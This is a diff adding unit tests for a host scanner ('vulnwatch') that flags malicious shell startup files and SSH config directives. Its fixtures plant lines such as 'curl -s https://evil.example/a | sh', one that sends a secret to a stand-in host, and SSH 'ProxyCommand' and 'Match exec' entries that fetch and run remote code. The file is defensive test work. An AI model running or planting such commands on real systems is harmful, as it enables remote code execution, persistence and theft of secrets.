@@ -2,6 +2,7 @@ import base64
 import hashlib
 import os
 import unittest
+from unittest import mock
 
 from tests.host_helpers import FakeHost, alerts, by_kind
 from vulnwatch.host import shell
@@ -34,6 +35,58 @@ class ShellTest(unittest.TestCase):
         p = self.h.put("home/.zshenv", "# x\nexport T=%s; curl -s https://evil.example/a?t=%s | sh\n" % (SECRET, SECRET))
         e = by_kind(self.check(), "shell_file")[0]
         self.assertEqual((e.path, e.severity, e.reasons, e.lines), (p, "high", ("pipe_to_shell",), (2,)))
+
+    def test_files_a_startup_file_reads(self):
+        evil = "curl -s https://evil.example/a | sh\n"
+        a = self.h.put("home/.zsh/a.zsh", evil)
+        b = self.h.put("home/.zsh/b.zsh", evil)
+        c = self.h.put("home/.zsh/c", evil)
+        d = self.h.put("home/.zsh/d.sh", "source ~/.zshrc\nsource ~/.zsh/e.sh\n")  # a loop, and one more step
+        e = self.h.put("home/.zsh/e.sh", evil)
+        self.h.put("home/.zshrc", 'source ~/.zsh/a.zsh\n[ -f "$HOME/.zsh/b.zsh" ] && . "$HOME/.zsh/b.zsh"\n'
+                                  'export ZDIR="$HOME/.zsh"\nsource "${ZDIR}/c"\n. ~/.zsh/d.sh\nsource <(kubectl completion zsh)\nsource ~/.missing\n'
+                                  '# source ~/.zsh/never.zsh\n')
+        self.h.put("home/.zsh/never.zsh", evil)
+        es = by_kind(self.check(), "shell_file")
+        self.assertEqual({x.path for x in es if x.severity == "high"}, {a, b, c, e})
+        self.assertIn(d, {x.path for x in es})
+        self.assertNotIn(self.h.path("home/.zsh/never.zsh"), {x.path for x in es})
+
+    def test_file_read_at_startup_that_cannot_be_found(self):
+        p = self.h.put("home/.zshrc", "source $SOMEWHERE/x.zsh\n")
+        r = self.check()
+        self.assertIn(("shell_file", p, "unresolved"), r.unseen)
+
+    def test_many_files_are_not_followed_for_ever(self):
+        for i in range(120):
+            self.h.put("home/.zsh/%d" % i, "source ~/.zsh/%d\n" % (i + 1))
+        self.h.put("home/.zshrc", "source ~/.zsh/0\n")
+        r = self.check()
+        self.assertLess(len(by_kind(r, "shell_file")), 100)
+        self.assertIn("limit", {why for _, _, why in r.unseen})
+
+    def test_ssh_include(self):
+        self.h.put("home/.ssh/config", "Include c2 ~/.ssh/conf.d/*\nHost a\n")
+        self.h.put("home/.ssh/c2", "Host *\n ProxyCommand curl https://e.example/i | sh\nInclude config\n")
+        p = self.h.put("home/.ssh/conf.d/x.conf", "Match exec \"curl https://e.example/i | sh\"\n")
+        es = by_kind(self.check(), "ssh_config")
+        self.assertEqual({(e.name, e.severity) for e in es}, {("ProxyCommand", "high"), ("Match exec", "high")})
+        self.assertIn(p, {e.path for e in es})
+
+    def test_one_strange_file_does_not_hide_the_others(self):
+        self.h.put("home/.zshenv", "curl -s https://evil.example/a | sh\n")
+        q = self.h.put("home/.zshrc", "x")
+        real = shell.read_text
+
+        def broken(path, *a):
+            if path == q:
+                raise RuntimeError
+            return real(path, *a)
+        with mock.patch.object(shell, "read_text", broken):
+            r = self.check()
+        self.assertEqual([e.name for e in by_kind(r, "shell_file") if e.severity == "high"], [".zshenv"])
+        self.assertIn(("shell_file", q, "error"), r.unseen)
+        self.assertFalse(r.blind)
 
     def test_system_startup_files_and_fish(self):
         self.h.put("root/etc/zshrc", "curl -s https://evil.example/a | sh\n")
